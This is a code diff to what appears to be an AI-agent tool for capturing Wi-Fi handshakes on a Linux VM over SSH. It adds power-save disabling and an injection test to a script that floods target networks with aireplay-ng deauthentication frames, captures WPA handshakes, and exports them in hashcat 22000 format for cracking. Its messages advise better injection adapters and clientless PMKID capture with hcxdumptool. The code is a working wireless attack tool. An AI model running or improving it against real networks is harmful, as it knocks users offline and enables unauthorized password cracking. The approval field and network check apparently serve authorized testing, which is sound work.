@@ -595,6 +595,10 @@ sudo -n airmon-ng start "$IFACE" >/dev/null 2>&1
 MON=$(iw dev | awk '/Interface/{i=$2}/type monitor/{print i}' | head -1)
 if [ -z "$MON" ]; then echo "MON=NONE"; exit 0; fi
 echo "MON=$MON"
+# Monitor-mode capture needs power save OFF, or the adapter sleeps between beacons and drops the
+# very EAPOL frames we are trying to catch. airmon-ng does not always clear it.
+sudo -n iw dev "$MON" set power_save off >/dev/null 2>&1 || iwconfig "$MON" power off >/dev/null 2>&1
+echo "POWERSAVE=$(iw dev "$MON" get power_save 2>/dev/null | grep -oE 'on|off' | head -1)"
 # Always probe first: confirm the BSSID is really on air, and learn its channel + the ESSID it
 # actually broadcasts. A user-typed "Name:MAC" is NOT proof the MAC is that network's BSSID.
 timeout -k 3 12 sudo -n airodump-ng --bssid "$BSSID" --output-format csv -w "$OUT.scan" "$MON" >/dev/null 2>&1
@@ -611,6 +615,12 @@ echo "CH=$CH"
 CHOPT=""; [ -n "$CH" ] && CHOPT="-c $CH"
 DJOB=""
 if [ "$DEAUTH" = "1" ]; then
+  # Confirm the adapter can actually INJECT before relying on deauth. A weak USB driver (notably
+  # rtw88 on RTL8821CU) fails TX silently ("failed to get tx report from firmware"), so deauth
+  # frames never leave the card and no handshake is ever forced — which looks like "no client".
+  [ -n "$CH" ] && sudo -n iw dev "$MON" set channel "$CH" >/dev/null 2>&1
+  INJ=$(timeout -k 3 15 sudo -n aireplay-ng --test "$MON" 2>&1)
+  if printf '%s' "$INJ" | grep -qiE "Injection is working|appears to be working"; then echo "INJECTION=ok"; else echo "INJECTION=fail"; fi
   ( sleep 5; for i in 1 2 3 4; do sudo -n aireplay-ng --deauth 4 -a "$BSSID" ${CLIENT:+-c $CLIENT} "$MON" >/dev/null 2>&1; sleep 6; done ) &
   DJOB=$!
 fi
@@ -813,16 +823,19 @@ def wifi_capture(ctx, args, session_id="", **kwargs):
         proc = _ssh_exec(ctx, script, duration + 60)
         sout = proc.stdout or ""
         parsed = dict(line.split("=", 1) for line in sout.splitlines() if "=" in line and line.split("=", 1)[0]
-                      in ("MON", "CH", "SEEN", "OBSERVED_ESSID", "HANDSHAKE", "HASH22000"))
+                      in ("MON", "CH", "SEEN", "OBSERVED_ESSID", "HANDSHAKE", "HASH22000", "POWERSAVE", "INJECTION"))
         handshake = parsed.get("HANDSHAKE") == "yes"
         hash_ok = parsed.get("HASH22000") == "yes"
         seen = parsed.get("SEEN")
         observed_essid = (parsed.get("OBSERVED_ESSID") or "").strip()
+        injection = parsed.get("INJECTION")      # ok|fail|None (only tested when deauth=on)
+        power_save = parsed.get("POWERSAVE")      # on|off after we tried to disable it
         record = {"run_id": run_id, "session_id": session_id, "event": "wifi_capture", "approval": mode,
                   "bssid": bssid, "essid": essid, "channel": parsed.get("CH") or chan, "deauth": deauth,
                   "backend": "parallels", "vm": _vm_name(ctx), "monitor_iface": parsed.get("MON"),
                   "bssid_seen_on_air": None if seen is None else seen == "yes", "observed_essid": observed_essid,
                   "handshake_captured": handshake, "hash22000_ready": hash_ok,
+                  "injection": injection, "power_save": power_save,
                   "capture_cap": f"{out}-01.cap", "capture_22000": f"{out}.22000" if hash_ok else None,
                   "ts": time.time(), "raw_tail": sout.strip()[-400:]}
         _save_artifact(ctx, session_id, record)
@@ -848,6 +861,21 @@ def wifi_capture(ctx, args, session_id="", **kwargs):
                 record["error"] = (f"BSSID {bssid} was not seen on air, and no AP sharing its router prefix "
                                    f"({_router_prefix(bssid)}:xx) is in range either. Check the address, the "
                                    "adapter's band (2.4 vs 5 GHz), range, or whether the AP is powered on.")
+        elif deauth and injection == "fail" and not handshake:
+            # The adapter can't inject, so the deauth never actually went out — this is NOT "no client".
+            record["error"] = ("Adapter INJECTION FAILED — the deauth frames were not transmitted, so no "
+                               "handshake could be forced (this is the driver/adapter, not a missing client). "
+                               "The RTL8821CU 'rtw88' driver is a known-bad injector. Fix: use an "
+                               "injection-capable adapter/driver (e.g. the morrownr/8821cu DKMS driver, or an "
+                               "Alfa AWUS036ACH / mt7612u), or try a clientless PMKID capture instead.")
+        elif not handshake and seen == "yes":
+            # On air but no handshake and injection was fine (or deauth off) -> most likely no client is
+            # associated to deauth. Point at a specific client or the PMKID path.
+            record["warning"] = ("On air but no handshake captured. If a client is connected, pass its MAC as "
+                                 "`client` and enable deauth; if NO client is associated, deauth cannot help — "
+                                 "use a clientless PMKID capture (hcxdumptool --exitoneapol=1).")
+            if power_save == "on":
+                record["warning"] += " Note: power_save is still ON (could not disable it) — frames may be dropped."
         elif observed_essid and essid and observed_essid.lower() != essid.lower():
             record["warning"] = (f"BSSID {bssid} is on air but broadcasts ESSID '{observed_essid}', not the "
                                  f"'{essid}' you named — confirm this is the intended network before cracking.")
